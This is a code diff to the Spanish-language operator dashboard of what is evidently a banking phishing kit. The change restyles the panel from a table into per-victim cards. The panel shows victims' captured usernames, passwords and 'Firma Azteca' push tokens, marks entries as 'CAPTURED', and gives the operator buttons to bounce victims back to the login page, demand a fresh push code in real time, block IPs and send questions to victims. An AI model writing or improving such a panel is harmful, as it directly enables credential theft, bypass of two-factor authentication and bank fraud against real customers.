@@ -90,7 +90,6 @@ if (isset($_GET['ajax_datos']) && isset($_SESSION['autenticado'])) {
         $lineas = (array)@file($ruta_datos, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
     }
     
-    // Leer respuestas del cliente
     $respuestas1 = file_exists($ruta_respuesta1) ? trim(@file_get_contents($ruta_respuesta1)) : '';
     $respuestas2 = file_exists($ruta_respuesta2) ? trim(@file_get_contents($ruta_respuesta2)) : '';
     
@@ -104,7 +103,7 @@ if (isset($_GET['ajax_datos']) && isset($_SESSION['autenticado'])) {
     exit();
 }
 
-// --- ENDPOINT AJAX PARA GUARDAR LAS 2 PREGUNTAS AL CLIENTE ---
+// --- ENDPOINT AJAX PARA GUARDAR LAS 2 PREGUNTAS ---
 if (isset($_GET['ajax_pregunta']) && isset($_SESSION['autenticado'])) {
     $num = isset($_GET['num']) ? intval($_GET['num']) : 0;
     $texto = isset($_GET['texto']) ? trim($_GET['texto']) : '';
@@ -375,6 +374,7 @@ if (!isset($_SESSION['autenticado'])):
         text-shadow: 0 0 10px var(--neon-red), 0 0 20px rgba(255, 0, 51, 0.6);
     }
     
+    /* --- PANEL DE PREGUNTAS --- */
     .mensaje-panel {
         position: relative;
         z-index: 2;
@@ -469,7 +469,7 @@ if (!isset($_SESSION['autenticado'])):
         letter-spacing: 1px;
     }
     
-    /* --- PANEL DE RESPUESTAS DEL CLIENTE --- */
+    /* --- PANEL DE RESPUESTAS --- */
     .respuestas-panel {
         position: relative;
         z-index: 2;
@@ -516,11 +516,11 @@ if (!isset($_SESSION['autenticado'])):
         color: #0a1a10;
     }
     
-    .respuesta-item {
-        margin-bottom: 8px;
+    .respuestas-grid {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 10px;
     }
-    
-    .respuesta-item:last-child { margin-bottom: 0; }
     
     .respuesta-item .label-resp {
         font-family: 'Orbitron', sans-serif;
@@ -540,9 +540,11 @@ if (!isset($_SESSION['autenticado'])):
         color: var(--neon-green);
         font-family: 'Share Tech Mono', monospace;
         font-size: 12px;
-        min-height: 20px;
+        min-height: 40px;
         word-break: break-word;
         text-shadow: 0 0 4px rgba(0, 255, 136, 0.4);
+        display: flex;
+        align-items: center;
     }
     
     .respuesta-item .valor-resp.vacio {
@@ -551,87 +553,184 @@ if (!isset($_SESSION['autenticado'])):
         text-shadow: none;
     }
     
-    .ips-panel {
+    /* ============================================================
+       TARJETAS HORIZONTALES POR USUARIO
+       ============================================================ */
+    .usuarios-container {
         position: relative;
         z-index: 2;
         margin-top: 15px;
+        display: flex;
+        flex-direction: column;
+        gap: 12px;
+    }
+    
+    .usuario-card {
         background: var(--panel-bg);
-        border-radius: 2px;
+        border-radius: 4px;
         border: 1px solid var(--panel-border);
         box-shadow: 0 0 20px rgba(255, 0, 51, 0.35);
-        overflow: hidden;
         backdrop-filter: blur(6px);
-        max-width: 480px;
-    }
-    
-    .ips-header {
-        padding: 8px 14px;
-        background: linear-gradient(135deg, rgba(255, 0, 51, 0.2), rgba(255, 0, 51, 0.08));
-        border-bottom: 1px solid var(--panel-border);
-        display: flex;
-        justify-content: space-between;
+        padding: 14px 18px;
+        display: grid;
+        grid-template-columns: auto 1fr 1fr 1fr auto auto;
         align-items: center;
+        gap: 16px;
+        transition: all 0.3s;
+        position: relative;
+        border-left-width: 4px;
     }
     
-    .ips-header h3 { 
-        margin: 0;
+    .usuario-card:hover {
+        box-shadow: 0 0 30px rgba(255, 0, 51, 0.6);
+        transform: translateY(-2px);
+    }
+    
+    .usuario-card .campo {
+        display: flex;
+        flex-direction: column;
+        gap: 4px;
+        min-width: 0;
+    }
+    
+    .usuario-card .campo-label {
         font-family: 'Orbitron', sans-serif;
-        font-size: 11px;
+        font-size: 9px;
         font-weight: 700;
-        color: var(--neon-red);
+        color: var(--text-dim);
         letter-spacing: 2px;
-        text-shadow: 0 0 8px rgba(255, 0, 51, 0.7);
+        text-transform: uppercase;
     }
     
-    .ips-body { 
-        padding: 6px 10px;
-        max-height: 120px;
-        overflow-y: auto;
-        font-size: 11px;
-    }
-    
-    .ip-row {
-        display: flex;
-        justify-content: space-between;
-        align-items: center;
-        padding: 6px 8px;
-        margin: 4px 0;
-        border-radius: 2px;
-        font-size: 11px;
-        transition: all 0.2s;
-    }
-    
-    .ip-row:hover { transform: translateX(2px); }
-    
-    .ip-address {
+    .usuario-card .campo-valor {
         font-family: 'Share Tech Mono', monospace;
-        font-weight: 700;
-        padding: 3px 9px;
+        font-size: 13px;
+        color: var(--text-primary);
+        word-break: break-word;
+        line-height: 1.3;
+    }
+    
+    .usuario-card .valor-ip {
+        display: inline-block;
+        padding: 5px 10px;
         border-radius: 2px;
-        font-size: 11px;
+        font-weight: 700;
+        font-size: 12px;
         letter-spacing: 0.5px;
     }
     
-    .ip-count {
+    .usuario-card .valor-usuario {
         color: #fff;
-        padding: 2px 8px;
-        border-radius: 10px;
-        font-size: 9px;
         font-weight: 700;
-        font-family: 'Orbitron', sans-serif;
+        font-size: 14px;
+        text-shadow: 0 0 6px rgba(255, 255, 255, 0.3);
     }
     
-    .ip-bloqueada {
-        background: #cc0000;
-        color: #fff;
-        padding: 1px 6px;
-        border-radius: 2px;
-        font-size: 9px;
-        margin-left: 4px;
+    .usuario-card .valor-clave {
+        color: var(--text-secondary);
+        font-family: 'Share Tech Mono', monospace;
+    }
+    
+    .usuario-card .valor-token {
+        color: var(--neon-red);
         font-weight: 700;
+        font-size: 16px;
+        letter-spacing: 3px;
+        text-shadow: 0 0 10px rgba(255, 0, 51, 0.8);
+    }
+    
+    .usuario-card .acciones {
+        display: flex;
+        flex-direction: column;
+        gap: 4px;
+    }
+    
+    .usuario-card .btn-accion-mini {
+        padding: 5px 10px;
+        border-radius: 2px;
         font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+        font-size: 9px;
         letter-spacing: 1px;
-        animation: pulse 1.5s infinite;
+        text-transform: uppercase;
+        cursor: pointer;
+        text-decoration: none;
+        text-align: center;
+        transition: all 0.3s;
+        border: 1px solid;
+        white-space: nowrap;
+    }
+    
+    .usuario-card .btn-cred-invalidas {
+        background: linear-gradient(135deg, #cc0022, #990011);
+        color: #fff;
+        border-color: #ff0033;
+        box-shadow: 0 0 8px rgba(255, 0, 51, 0.4);
+    }
+    .usuario-card .btn-cred-invalidas:hover {
+        background: #ff0033;
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.9);
+    }
+    
+    .usuario-card .btn-pedir-push {
+        background: linear-gradient(135deg, #cc6600, #994d00);
+        color: #fff;
+        border-color: #ffaa00;
+        box-shadow: 0 0 8px rgba(255, 170, 0, 0.4);
+    }
+    .usuario-card .btn-pedir-push:hover {
+        background: #ffaa00;
+        color: #1a0a00;
+        box-shadow: 0 0 20px rgba(255, 170, 0, 0.9);
+    }
+    
+    .usuario-card .btn-block-ip {
+        background: #0a0000;
+        color: #ff0033;
+        border-color: #ff0033;
+        box-shadow: 0 0 8px rgba(255, 0, 51, 0.4);
+    }
+    .usuario-card .btn-block-ip:hover {
+        background: #ff0033;
+        color: #fff;
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.9);
+    }
+    
+    .usuario-card .btn-unblock-ip {
+        background: rgba(0, 255, 136, 0.1);
+        color: #00ff88;
+        border-color: #00ff88;
+        box-shadow: 0 0 8px rgba(0, 255, 136, 0.4);
+    }
+    .usuario-card .btn-unblock-ip:hover {
+        background: #00ff88;
+        color: #0a1a10;
+        box-shadow: 0 0 20px rgba(0, 255, 136, 0.9);
+    }
+    
+    .estado-badge {
+        display: inline-block;
+        padding: 4px 10px;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-size: 10px;
+        font-weight: 700;
+        letter-spacing: 1px;
+        text-align: center;
+    }
+    
+    .badge-pend { 
+        color: #ff3366;
+        background: rgba(255, 0, 51, 0.15);
+        border: 1px solid rgba(255, 0, 51, 0.4);
+        animation: pulse 2s infinite;
+    }
+    
+    .badge-ok { 
+        color: #00ff88;
+        background: rgba(0, 255, 136, 0.1);
+        border: 1px solid rgba(0, 255, 136, 0.4);
+        box-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
     }
     
     @keyframes pulse {
@@ -639,65 +738,30 @@ if (!isset($_SESSION['autenticado'])):
         50% { box-shadow: 0 0 15px #ff0033, 0 0 25px #ff0033; }
     }
     
-    .empty-state { text-align: center; color: var(--text-dim); padding: 8px; font-size: 10px; letter-spacing: 2px; }
-    
-    .table-container { 
-        position: relative;
-        z-index: 2;
-        margin-top: 15px;
+    .empty-usuarios {
+        text-align: center;
+        color: var(--text-dim);
+        padding: 40px 20px;
+        font-size: 12px;
+        letter-spacing: 2px;
         background: var(--panel-bg);
         border-radius: 2px;
         border: 1px solid var(--panel-border);
-        box-shadow: 0 0 20px rgba(255, 0, 51, 0.35);
-        overflow-x: auto;
         backdrop-filter: blur(6px);
     }
     
-    table { width: 100%; border-collapse: collapse; text-align: left; font-size: 13px; }
-    
-    th, td { padding: 10px 14px; border-bottom: 1px solid rgba(255, 0, 51, 0.15); color: var(--text-primary); }
-    
-    th { 
-        background: linear-gradient(135deg, rgba(255, 0, 51, 0.3), rgba(255, 0, 51, 0.12));
-        color: var(--neon-red);
-        text-transform: uppercase;
-        font-family: 'Orbitron', sans-serif;
-        font-size: 10px;
-        font-weight: 700;
-        letter-spacing: 2px;
-        text-shadow: 0 0 8px rgba(255, 0, 51, 0.8);
-        border-bottom: 1px solid var(--neon-red);
-    }
-    
-    tr:hover { background: rgba(255, 0, 51, 0.06); }
-    
-    .btn-accion { 
-        background: var(--neon-red-dark);
+    .badge-bloqueada {
+        background: #cc0000;
         color: #fff;
-        border: 1px solid var(--neon-red);
-        padding: 6px 10px;
+        padding: 2px 8px;
         border-radius: 2px;
-        cursor: pointer;
+        font-size: 9px;
+        margin-left: 6px;
         font-weight: 700;
-        text-decoration: none;
-        display: inline-block;
-        font-size: 10px;
-        margin: 2px;
         font-family: 'Orbitron', sans-serif;
         letter-spacing: 1px;
-        text-transform: uppercase;
-        transition: all 0.3s;
-        box-shadow: 0 0 8px rgba(255, 0, 51, 0.4);
+        animation: pulse 1.5s infinite;
     }
-    
-    .btn-accion:hover { 
-        background: var(--neon-red);
-        box-shadow: 0 0 20px rgba(255, 0, 51, 0.9);
-        transform: translateY(-1px);
-    }
-    
-    .btn-user { background: rgba(255, 0, 51, 0.5); }
-    .btn-block { background: #0a0000; border-color: var(--neon-red); }
     
     .btn-borrar { 
         background: linear-gradient(135deg, #ff0033, #990022);
@@ -730,32 +794,6 @@ if (!isset($_SESSION['autenticado'])):
     }
     .logout:hover { background: var(--neon-red); color: #fff; box-shadow: 0 0 20px rgba(255, 0, 51, 0.9); }
     
-    .badge-pend { 
-        color: #ff3366;
-        font-weight: 700;
-        background: rgba(255, 0, 51, 0.15);
-        padding: 3px 10px;
-        border-radius: 2px;
-        font-family: 'Orbitron', sans-serif;
-        font-size: 10px;
-        letter-spacing: 1px;
-        border: 1px solid rgba(255, 0, 51, 0.4);
-        animation: pulse 2s infinite;
-    }
-    
-    .badge-ok { 
-        color: #00ff88;
-        font-weight: 700;
-        background: rgba(0, 255, 136, 0.1);
-        padding: 3px 10px;
-        border-radius: 2px;
-        font-family: 'Orbitron', sans-serif;
-        font-size: 10px;
-        letter-spacing: 1px;
-        border: 1px solid rgba(0, 255, 136, 0.4);
-        box-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
-    }
-    
     .test-btn { 
         padding: 9px 13px;
         color: #fff;
@@ -772,15 +810,13 @@ if (!isset($_SESSION['autenticado'])):
     }
     .test-btn:hover { box-shadow: 0 0 20px rgba(255, 0, 51, 0.8); }
     
-    #total-conectados {
-        background: var(--neon-red);
-        padding: 3px 10px;
-        border-radius: 2px;
-        font-size: 10px;
-        font-weight: 700;
-        font-family: 'Orbitron', sans-serif;
-        letter-spacing: 2px;
-        box-shadow: 0 0 15px rgba(255, 0, 51, 0.8);
+    /* --- RESPONSIVE --- */
+    @media (max-width: 900px) {
+        .usuario-card {
+            grid-template-columns: 1fr;
+            gap: 10px;
+        }
+        .respuestas-grid { grid-template-columns: 1fr; }
     }
 </style>
 </head>
@@ -803,21 +839,13 @@ if (!isset($_SESSION['autenticado'])):
     <div class="mensaje-panel">
         <div class="row">
             <span class="label">⬢ PREGUNTA 1:</span>
-            <input 
-                type="text" 
-                id="pregunta1Admin" 
-                placeholder="Escribe la primera pregunta para el cliente..." 
-                maxlength="150">
+            <input type="text" id="pregunta1Admin" placeholder="Escribe la primera pregunta para el cliente..." maxlength="150">
             <button onclick="enviarPregunta(1)" class="btn-enviar">📡 ENVIAR</button>
             <button onclick="limpiarPregunta(1)" class="btn-limpiar">✖ LIMPIAR</button>
         </div>
         <div class="row">
             <span class="label">⬢ PREGUNTA 2:</span>
-            <input 
-                type="text" 
-                id="pregunta2Admin" 
-                placeholder="Escribe la segunda pregunta para el cliente..." 
-                maxlength="150">
+            <input type="text" id="pregunta2Admin" placeholder="Escribe la segunda pregunta para el cliente..." maxlength="150">
             <button onclick="enviarPregunta(2)" class="btn-enviar">📡 ENVIAR</button>
             <button onclick="limpiarPregunta(2)" class="btn-limpiar">✖ LIMPIAR</button>
         </div>
@@ -825,50 +853,30 @@ if (!isset($_SESSION['autenticado'])):
     </div>
 
     <!-- ============================================================
-         PANEL DE RESPUESTAS DEL CLIENTE (2 CASILLAS)
+         PANEL DE RESPUESTAS DEL CLIENTE
          ============================================================ -->
     <div class="respuestas-panel">
         <div class="header-resp">
             <span class="titulo">📥 RESPUESTAS DEL CLIENTE</span>
-            <button class="btn-clear-resp" onclick="limpiarRespuestas()">🗑️ LIMPIAR RESPUESTAS</button>
+            <button class="btn-clear-resp" onclick="limpiarRespuestas()">🗑️ LIMPIAR</button>
         </div>
-        <div class="respuesta-item">
-            <span class="label-resp">⬢ RESPUESTA 1:</span>
-            <div class="valor-resp vacio" id="respuesta1Display">// ESPERANDO RESPUESTA DEL CLIENTE //</div>
-        </div>
-        <div class="respuesta-item">
-            <span class="label-resp">⬢ RESPUESTA 2:</span>
-            <div class="valor-resp vacio" id="respuesta2Display">// ESPERANDO RESPUESTA DEL CLIENTE //</div>
-        </div>
-    </div>
-
-    <div class="ips-panel">
-        <div class="ips-header">
-            <h3>⬢ IPs CONECTADAS</h3>
-            <span id="total-conectados">0 ONLINE</span>
-        </div>
-        <div class="ips-body" id="ips-lista">
-            <div class="empty-state">// ESPERANDO CONEXIONES //</div>
+        <div class="respuestas-grid">
+            <div class="respuesta-item">
+                <span class="label-resp">⬢ RESPUESTA 1:</span>
+                <div class="valor-resp vacio" id="respuesta1Display">// ESPERANDO RESPUESTA //</div>
+            </div>
+            <div class="respuesta-item">
+                <span class="label-resp">⬢ RESPUESTA 2:</span>
+                <div class="valor-resp vacio" id="respuesta2Display">// ESPERANDO RESPUESTA //</div>
+            </div>
         </div>
     </div>
 
-    <div class="table-container">
-        <table>
-            <thead>
-                <tr>
-                    <th>Timestamp</th>
-                    <th>IP Address</th>
-                    <th>Usuario</th>
-                    <th>Clave</th>
-                    <th>Token</th>
-                    <th>Status</th>
-                    <th>Actions</th>
-                </tr>
-            </thead>
-            <tbody id="tabla-cuerpo">
-                <tr><td colspan="7" style="text-align:center; padding: 20px; color: var(--text-dim); letter-spacing: 2px;">// INITIALIZING DATA STREAM //</td></tr>
-            </tbody>
-        </table>
+    <!-- ============================================================
+         TARJETAS HORIZONTALES POR USUARIO
+         ============================================================ -->
+    <div class="usuarios-container" id="usuarios-container">
+        <div class="empty-usuarios">// INITIALIZING DATA STREAM //</div>
     </div>
 
     <script>
@@ -890,7 +898,7 @@ if (!isset($_SESSION['autenticado'])):
         <?php endif; ?>
 
         // ============================================
-        // ENVÍO Y LIMPIEZA DE LAS 2 PREGUNTAS AL CLIENTE
+        // PREGUNTAS AL CLIENTE
         // ============================================
         function enviarPregunta(num) {
             const inputId = num === 1 ? 'pregunta1Admin' : 'pregunta2Admin';
@@ -943,9 +951,6 @@ if (!isset($_SESSION['autenticado'])):
             });
         }
 
-        // ============================================
-        // LIMPIAR RESPUESTAS DEL CLIENTE
-        // ============================================
         function limpiarRespuestas() {
             if (!confirm('¿Limpiar las respuestas del cliente?')) return;
 
@@ -956,16 +961,18 @@ if (!isset($_SESSION['autenticado'])):
             .then(res => res.text())
             .then(data => {
                 if (data === 'OK') {
-                    document.getElementById('respuesta1Display').textContent = '// ESPERANDO RESPUESTA DEL CLIENTE //';
-                    document.getElementById('respuesta1Display').classList.add('vacio');
-                    document.getElementById('respuesta2Display').textContent = '// ESPERANDO RESPUESTA DEL CLIENTE //';
-                    document.getElementById('respuesta2Display').classList.add('vacio');
+                    const d1 = document.getElementById('respuesta1Display');
+                    const d2 = document.getElementById('respuesta2Display');
+                    d1.textContent = '// ESPERANDO RESPUESTA //';
+                    d1.classList.add('vacio');
+                    d2.textContent = '// ESPERANDO RESPUESTA //';
+                    d2.classList.add('vacio');
                 }
             });
         }
 
         // ============================================
-        // COLOR ÚNICO POR IP — Algoritmo GOLDEN RATIO
+        // COLOR ÚNICO POR IP
         // ============================================
         function colorForIP(ip) {
             let sum = 0;
@@ -976,7 +983,6 @@ if (!isset($_SESSION['autenticado'])):
             
             return {
                 bg:      `hsla(${hue}, 90%, 55%, 0.22)`,
-                bgHover: `hsla(${hue}, 90%, 55%, 0.40)`,
                 border:  `hsla(${hue}, 95%, 65%, 0.85)`,
                 text:    `hsl(${hue}, 100%, 80%)`,
                 glow:    `hsla(${hue}, 95%, 65%, 0.75)`
@@ -996,11 +1002,9 @@ if (!isset($_SESSION['autenticado'])):
             .then(data => {
                 let lineas = data.lineas || [];
                 let ips_bloqueadas = data.bloqueados || [];
-                let tbody = document.getElementById('tabla-cuerpo');
+                let container = document.getElementById('usuarios-container');
 
-                // ============================================
-                // MOSTRAR RESPUESTAS DEL CLIENTE
-                // ============================================
+                // --- RESPUESTAS DEL CLIENTE ---
                 const r1 = (data.respuestas1 || '').trim();
                 const r2 = (data.respuestas2 || '').trim();
 
@@ -1025,13 +1029,9 @@ if (!isset($_SESSION['autenticado'])):
                     }
                 }
 
-                // ============================================
-                // RESTO DEL PANEL (IPs, tabla, etc.)
-                // ============================================
+                // --- SIN DATOS ---
                 if (lineas.length === 0) {
-                    tbody.innerHTML = '<tr><td colspan="7" style="text-align:center; padding: 20px; color: var(--text-dim); letter-spacing: 2px;">// NO DATA CAPTURED //</td></tr>';
-                    document.getElementById('ips-lista').innerHTML = '<div class="empty-state">// ESPERANDO CONEXIONES //</div>';
-                    document.getElementById('total-conectados').textContent = '0 ONLINE';
+                    container.innerHTML = '<div class="empty-usuarios">// NO DATA CAPTURED //</div>';
                     ultimoTotal = 0;
                     ultimosTokens = 0;
                     primeraCarga = false;
@@ -1049,63 +1049,25 @@ if (!isset($_SESSION['autenticado'])):
                 ultimoTotal = lineas.length;
                 ultimosTokens = tokensActuales;
 
+                // --- AGRUPAR POR USUARIO ---
                 let clientes = {};
-                let contadorIPs = {};
-
                 lineas.forEach(linea => {
                     let partes = linea.split(" | ");
-                    let fila = { fecha: '', ip: 'IP Desconocida', usuario: 'Desconocido', clave: '', token: 'Pendiente' };
+                    let fila = { ip: 'IP Desconocida', usuario: 'Desconocido', clave: '', token: 'Pendiente' };
 
                     partes.forEach(parte => {
-                        if (parte.includes('Fecha:')) fila.fecha = parte.replace('Fecha:', '').trim();
                         if (parte.includes('IP:')) fila.ip = parte.replace('IP:', '').trim();
                         if (parte.includes('Usuario/Cuenta:')) fila.usuario = parte.replace('Usuario/Cuenta:', '').trim();
                         if (parte.includes('Clave:')) fila.clave = parte.replace('Clave:', '').trim();
                         if (parte.includes('Firma Azteca / Token:')) fila.token = parte.replace('Firma Azteca / Token:', '').trim();
                     });
 
-                    if (fila.ip && fila.ip !== 'IP Desconocida') {
-                        contadorIPs[fila.ip] = (contadorIPs[fila.ip] || 0) + 1;
-                    }
-
                     if (!clientes[fila.usuario] || fila.token !== 'Pendiente') {
                         clientes[fila.usuario] = fila;
                     }
                 });
 
-                let totalIPsUnicas = Object.keys(contadorIPs).length;
-                document.getElementById('total-conectados').textContent = totalIPsUnicas + ' ONLINE';
-
-                let ipsArray = Object.keys(contadorIPs).map(ip => ({
-                    ip: ip,
-                    count: contadorIPs[ip],
-                    bloqueada: ips_bloqueadas.map(i => i.trim()).includes(ip.trim())
-                })).sort((a, b) => b.count - a.count);
-
-                let ipsHtml = '';
-                if (ipsArray.length === 0) {
-                    ipsHtml = '<div class="empty-state">// ESPERANDO CONEXIONES //</div>';
-                } else {
-                    ipsArray.forEach(item => {
-                        let c = colorForIP(item.ip);
-                        let bloqueoTag = item.bloqueada ? '<span class="ip-bloqueada">⛔</span>' : '';
-                        ipsHtml += `
-                            <div class="ip-row" style="background: ${c.bg}; border: 1px solid ${c.border}; box-shadow: 0 0 12px ${c.glow};" 
-                                 onmouseover="this.style.background='${c.bgHover}'" 
-                                 onmouseout="this.style.background='${c.bg}'">
-                                <div>
-                                    <span class="ip-address" style="background: ${c.bg}; color: ${c.text}; border: 1px solid ${c.border}; text-shadow: 0 0 8px ${c.glow};">${escapeHtml(item.ip)}</span>
-                                    ${bloqueoTag}
-                                </div>
-                                <div>
-                                    <span class="ip-count" style="background: ${c.border}; box-shadow: 0 0 10px ${c.glow};">${item.count}</span>
-                                </div>
-                            </div>
-                        `;
-                    });
-                }
-                document.getElementById('ips-lista').innerHTML = ipsHtml;
-
+                // --- GENERAR TARJETAS HORIZONTALES ---
                 let html = '';
                 Object.keys(clientes).reverse().forEach(usr => {
                     let info = clientes[usr];
@@ -1113,38 +1075,59 @@ if (!isset($_SESSION['autenticado'])):
                     let c = colorForIP(ip_cliente);
                     
                     let esta_bloqueada = ips_bloqueadas.map(i => i.trim()).includes(ip_cliente.trim());
-                    let botonBloqueo = esta_bloqueada 
-                        ? `<a href="panel.php?accion=desbloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion" style="background:#00aa44; border-color:#00ff88;">UNBLOCK</a>`
-                        : `<a href="panel.php?accion=bloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion btn-block">BLOCK IP</a>`;
+                    let bloqueoBadge = esta_bloqueada ? '<span class="badge-bloqueada">⛔ BLOCKED</span>' : '';
 
-                    html += `<tr style="border-left: 3px solid ${c.border};">
-                        <td style="font-family: 'Share Tech Mono', monospace; color: var(--text-secondary);">${escapeHtml(info.fecha)}</td>
-                        <td><span style="background: ${c.bg}; color: ${c.text}; padding:4px 10px; border-radius:2px; font-weight:bold; font-family: 'Share Tech Mono', monospace; border: 1px solid ${c.border}; text-shadow: 0 0 8px ${c.glow}; box-shadow: 0 0 10px ${c.glow};">${escapeHtml(ip_cliente)}</span></td>
-                        <td style="color: ${c.text}; font-weight: bold; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(info.usuario)}</td>
-                        <td style="color: var(--text-secondary); font-family: 'Share Tech Mono', monospace;">${escapeHtml(info.clave)}</td>
-                        <td><span style="font-family: 'Share Tech Mono', monospace; font-size: 15px; color: var(--neon-red); font-weight: bold; text-shadow: 0 0 10px rgba(255, 0, 51, 0.8); letter-spacing: 2px;">${escapeHtml(info.token)}</span></td>
-                        <td>${info.token === 'Pendiente' ? '<span class="badge-pend">⏳ PENDING</span>' : '<span class="badge-ok">✓ CAPTURED</span>'}</td>
-                        <td>
-                            <a href="panel.php?accion=login_invalido" 
-                               class="btn-accion" 
-                               style="background: linear-gradient(135deg, #cc0022, #990011); border-color: #ff0033;" 
-                               title="Marca usuario y clave como INVÁLIDOS. El cliente vuelve al login a reintentar."
-                               onclick="return confirm('¿Marcar credenciales como INVÁLIDAS?\\n\\nEl cliente verá error y volverá al login.');">
-                               🚫 CRED. INVÁLIDAS
-                            </a>
-                            <a href="panel.php?accion=token_invalido" 
-                               class="btn-accion" 
-                               style="background: linear-gradient(135deg, #cc6600, #994d00); border-color: #ffaa00; color:#fff;" 
-                               title="Interrumpe la pantalla de espera del cliente y le pide un NUEVO código push."
-                               onclick="return confirm('¿PEDIR NUEVO CÓDIGO PUSH?\\n\\nEl cliente será interrumpido y volverá a la pantalla del código push.');">
-                               🔄 PEDIR NUEVO PUSH
-                            </a>
-                            ${botonBloqueo}
-                        </td>
-                    </tr>`;
+                    let btnBloqueo = esta_bloqueada 
+                        ? `<a href="panel.php?accion=desbloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion-mini btn-unblock-ip">🔓 UNBLOCK</a>`
+                        : `<a href="panel.php?accion=bloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion-mini btn-block-ip">⛔ BLOCK IP</a>`;
+
+                    html += `
+                        <div class="usuario-card" style="border-left-color: ${c.border}; box-shadow: 0 0 20px ${c.glow};">
+                            <div class="campo">
+                                <span class="campo-label">IP Address ${bloqueoBadge}</span>
+                                <span class="valor-ip" style="background: ${c.bg}; color: ${c.text}; border: 1px solid ${c.border}; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(ip_cliente)}</span>
+                            </div>
+                            
+                            <div class="campo">
+                                <span class="campo-label">Usuario</span>
+                                <span class="campo-valor valor-usuario" style="color: ${c.text}; text-shadow: 0 0 6px ${c.glow};">${escapeHtml(info.usuario)}</span>
+                            </div>
+                            
+                            <div class="campo">
+                                <span class="campo-label">Clave</span>
+                                <span class="campo-valor valor-clave">${escapeHtml(info.clave)}</span>
+                            </div>
+                            
+                            <div class="campo">
+                                <span class="campo-label">Token Push</span>
+                                <span class="campo-valor valor-token">${escapeHtml(info.token)}</span>
+                            </div>
+                            
+                            <div class="campo">
+                                <span class="campo-label">Estado</span>
+                                <span class="estado-badge ${info.token === 'Pendiente' ? 'badge-pend' : 'badge-ok'}">
+                                    ${info.token === 'Pendiente' ? '⏳ PENDING' : '✓ CAPTURED'}
+                                </span>
+                            </div>
+                            
+                            <div class="acciones">
+                                <a href="panel.php?accion=login_invalido" 
+                                   class="btn-accion-mini btn-cred-invalidas" 
+                                   onclick="return confirm('¿Marcar credenciales como INVÁLIDAS?\\n\\nEl cliente volverá al login.');">
+                                   🚫 CRED
+                                </a>
+                                <a href="panel.php?accion=token_invalido" 
+                                   class="btn-accion-mini btn-pedir-push" 
+                                   onclick="return confirm('¿PEDIR NUEVO CÓDIGO PUSH?\\n\\nEl cliente volverá a la pantalla del push.');">
+                                   🔄 PUSH
+                                </a>
+                                ${btnBloqueo}
+                            </div>
+                        </div>
+                    `;
                 });
 
-                tbody.innerHTML = html;
+                container.innerHTML = html;
             })
             .catch(err => console.log("Error de sincronización", err));
         }
